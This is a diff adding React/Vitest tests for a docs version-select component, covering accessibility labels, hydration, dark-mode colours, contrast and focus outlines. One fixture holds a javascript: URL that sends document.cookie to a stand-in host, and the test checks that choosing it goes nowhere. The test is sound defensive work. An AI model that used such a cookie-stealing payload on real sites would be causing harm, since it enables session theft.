@@ -1,7 +1,11 @@
-import { render, screen } from '@testing-library/react';
+import { act, render, screen, within } from '@testing-library/react';
 import userEvent from '@testing-library/user-event';
-import { describe, expect, it, vi } from 'vitest';
+import { hydrateRoot } from 'react-dom/client';
+import { renderToString } from 'react-dom/server';
+import { afterEach, describe, expect, it, vi } from 'vitest';
 
+import { below, colorValue, docsColor, focusRingFaults } from '../../test-contrast';
+import type { ContrastPair } from '../../test-contrast';
 import { DocsRouterProvider } from './docs-router';
 import { VersionSelect } from './version-select';
 import type { DocsVersion } from './version-select';
@@ -25,6 +29,13 @@ function draw() {
     return { navigate, user: userEvent.setup() };
 }
 
+afterEach(() => {
+    vi.unstubAllGlobals();
+    vi.restoreAllMocks();
+});
+
+const combobox = () => screen.getByRole('combobox', { name: 'Docs version' });
+
 describe('VersionSelect', () => {
     it('shows the version being read', () => {
         draw();
@@ -37,8 +48,9 @@ describe('VersionSelect', () => {
 
         await user.click(screen.getByRole('combobox', { name: 'Docs version' }));
 
+        // A screen reader hears "Version 1.x, latest", with a separator.
         expect(screen.getAllByRole('option').map((option) => option.textContent)).toEqual([
-            'Version 1.xlatest',
+            'Version 1.x, latest',
             'Version 0.x',
             'Version 0.1',
         ]);
@@ -60,5 +72,191 @@ describe('VersionSelect', () => {
         await user.click(screen.getByRole('option', { name: 'Version 0.1' }));
 
         expect(navigate).not.toHaveBeenCalled();
+    });
+});
+
+describe('a version with nowhere to go', () => {
+    it('is listed but cannot be picked', async () => {
+        const { user } = draw();
+
+        await user.click(combobox());
+
+        expect(screen.getByRole('option', { name: 'Version 0.1' })).toHaveAttribute('aria-disabled', 'true');
+        expect(screen.getByRole('option', { name: /Version 1\.x/ })).not.toHaveAttribute('aria-disabled', 'true');
+    });
+});
+
+describe('the version being read', () => {
+    it('shows a version the list does not hold by its id', () => {
+        render(<VersionSelect version="0.9" versions={versions} />);
+
+        expect(combobox()).toHaveTextContent('Version 0.9');
+    });
+
+    it('renders on the server with the version shown, and hydrates without a mismatch', async () => {
+        const host = document.createElement('div');
+        const errors = vi.spyOn(console, 'error').mockImplementation(() => {});
+        const recoverable = vi.fn();
+        const select = <VersionSelect version="0.x" versions={versions} />;
+
+        host.innerHTML = renderToString(select);
+        document.body.append(host);
+
+        try {
+            expect(within(host).getByRole('combobox')).toHaveTextContent('Version 0.x');
+
+            const root = await act(async () => hydrateRoot(host, select, { onRecoverableError: recoverable }));
+
+            expect(within(host).getByRole('combobox')).toHaveTextContent('Version 0.x');
+            expect(recoverable).not.toHaveBeenCalled();
+            expect(errors).not.toHaveBeenCalled();
+
+            act(() => root.unmount());
+        } finally {
+            host.remove();
+        }
+    });
+});
+
+/** A class's variants and its utility: `focus-visible:` and `outline-docs-accent`. A colon inside brackets is the utility's own. */
+function parts(name: string): { variants: string; utility: string } {
+    let depth = 0;
+    let at = -1;
+
+    for (const [index, char] of [...name].entries()) {
+        depth += char === '[' ? 1 : char === ']' ? -1 : 0;
+        at = char === ':' && depth === 0 ? index : at;
+    }
+
+    return { variants: name.slice(0, at + 1), utility: name.slice(at + 1) };
+}
+
+/**
+ * Each class under `root`, and on it, that .dark would change, as the docs
+ * components are drawn light: a `dark:` class; a colour whose light and dark
+ * values differ, as the shadcn theme's do; or an edge with a width but no
+ * colour of its own, which takes the theme's --border. As in docs-search.test.tsx.
+ */
+function darkened(root: Element): string[] {
+    const colourOf = (utility: string) => /^(?:bg|text|border(?:-[xytrbl])?|outline|ring|fill|stroke|divide)-(.+?)(?:\/\d+)?$/.exec(utility)?.[1];
+    const themed = (colour: string | undefined) =>
+        colour !== undefined && colorValue(colour, 'light') !== null && colorValue(colour, 'light') !== colorValue(colour, 'dark');
+
+    return [root, ...root.querySelectorAll('*')].flatMap((element) => {
+        const names = (element.getAttribute('class') ?? '').split(/\s+/).filter(Boolean);
+        const width = names.some((name) => /^(?:border(?:-[xytrbl])?(?:-\d+)?|\[border(?:-\w+)?-width:[^\]]+\])$/.test(name));
+        const edgeColour = names.some((name) => {
+            const colour = /^border(?:-[xytrbl])?-(.+?)(?:\/\d+)?$/.exec(name)?.[1];
+
+            return colour !== undefined && (colorValue(colour, 'light') !== null || /^(?:transparent|current|inherit)$/.test(colour));
+        });
+
+        return [
+            ...names.filter((name) => /(?:^|:)dark:/.test(parts(name).variants) || themed(colourOf(parts(name).utility))),
+            ...(width && !edgeColour ? [`<${element.tagName.toLowerCase()}> has an edge with no colour of its own`] : []),
+        ];
+    });
+}
+
+describe('the colours', () => {
+    /** Opens the list, with the version being read highlighted, and gives the box Radix paints it in. */
+    async function opened(user: ReturnType<typeof userEvent.setup>) {
+        await user.click(combobox());
+
+        const list = screen.getByRole('listbox');
+
+        expect(within(list).getByRole('option', { name: 'Version 0.x' })).toHaveAttribute('data-highlighted');
+
+        // The list's own box: Radix puts the listbox inside the content it paints.
+        return list.closest<HTMLElement>('[data-radix-popper-content-wrapper] > *') ?? list;
+    }
+
+    it('draws the button and the list in the docs colours, which .dark leaves light', async () => {
+        const { user } = draw();
+
+        expect(darkened(combobox().parentElement!)).toEqual([]);
+        expect(darkened(await opened(user))).toEqual([]);
+    });
+
+    it('keeps text at 4.5:1, and icons and the highlighted outline at 3:1', async () => {
+        const { user } = draw();
+        const trigger = combobox();
+        const chevron = trigger.querySelector('svg')!;
+
+        expect(below(4.5, [['button', docsColor(trigger.className, 'text'), [docsColor(trigger.className, 'bg')]]])).toEqual([]);
+        expect(below(3, [['chevron', docsColor(chevron.getAttribute('class')!, 'text'), [docsColor(trigger.className, 'bg')]]])).toEqual([]);
+
+        const box = await opened(user);
+        const panel = [docsColor(box.className, 'bg')];
+        const options = within(box).getAllByRole('option');
+        const fill = (option: HTMLElement) => (option.hasAttribute('data-highlighted') ? [docsColor(option.className, 'data-[highlighted]:bg')] : panel);
+        const text = (option: HTMLElement) => (option.hasAttribute('data-disabled') ? docsColor(option.className, 'data-[disabled]:text') : docsColor(option.className, 'text'));
+        const highlighted = options.find((option) => option.hasAttribute('data-highlighted'))!;
+
+        expect(options.some((option) => option.hasAttribute('data-disabled'))).toBe(true);
+        expect(
+            below(4.5, [
+                ...options.map((option): ContrastPair => [`option "${option.textContent}"`, text(option), fill(option)]),
+                ...options.flatMap((option) =>
+                    [...option.querySelectorAll<HTMLElement>('span.text-xs')].map((label): ContrastPair => [`"${label.textContent}" in ${option.textContent}`, docsColor(label.className, 'text'), fill(option)]),
+                ),
+            ]),
+        ).toEqual([]);
+        expect(
+            below(3, [
+                ...options.flatMap((option) =>
+                    [...option.querySelectorAll('svg')].map((svg): ContrastPair => [`check in ${option.textContent}`, docsColor(svg.getAttribute('class')!, 'text'), fill(option)]),
+                ),
+                ['highlighted outline', docsColor(highlighted.className, 'data-[highlighted]:outline'), fill(highlighted)],
+            ]),
+        ).toEqual([]);
+    });
+
+    it('draws the docs focus, FOCUS.ring, on its button, and marks the highlighted version with a solid 2px outline', async () => {
+        const { user } = draw();
+
+        expect(focusRingFaults(combobox().parentElement!)).toEqual([]);
+
+        const box = await opened(user);
+        const mark = ['outline-solid', '[outline-width:2px]', '-outline-offset-2', 'outline-docs-accent'].map((token) => `data-[highlighted]:${token}`);
+
+        for (const option of within(box).getAllByRole('option')) {
+            expect(mark.filter((token) => !option.classList.contains(token)), option.textContent!).toEqual([]);
+            expect([...option.classList].filter((token) => /(?:^|:)(?:outline-\d+|ring(?:-.+)?)$/.test(token))).toEqual([]);
+        }
+    });
+});
+
+describe('a version whose URL is not a web page', () => {
+    const hostile: DocsVersion[] = [
+        { id: '1.x', label: '1.x', latest: true, url: "javascript:fetch('//evil.example/?'+document.cookie)" },
+        { id: '0.x', label: '0.x', latest: false, url: '/docs/0.x/gates' },
+    ];
+
+    it("goes nowhere through the host's router", async () => {
+        const navigate = vi.fn();
+        const user = userEvent.setup();
+
+        render(
+            <DocsRouterProvider navigate={navigate}>
+                <VersionSelect version="0.x" versions={hostile} />
+            </DocsRouterProvider>,
+        );
+        await user.click(combobox());
+        await user.click(screen.getByRole('option', { name: /Version 1\.x/ }));
+
+        expect(navigate).not.toHaveBeenCalled();
+    });
+
+    it('goes nowhere without a router, where navigating loads the page', async () => {
+        const assign = vi.fn();
+        const user = userEvent.setup();
+
+        vi.stubGlobal('location', { href: 'https://docs.example.com/docs/0.x/gates', assign });
+        render(<VersionSelect version="0.x" versions={hostile} />);
+        await user.click(combobox());
+        await user.click(screen.getByRole('option', { name: /Version 1\.x/ }));
+
+        expect(assign).not.toHaveBeenCalled();
     });
 });
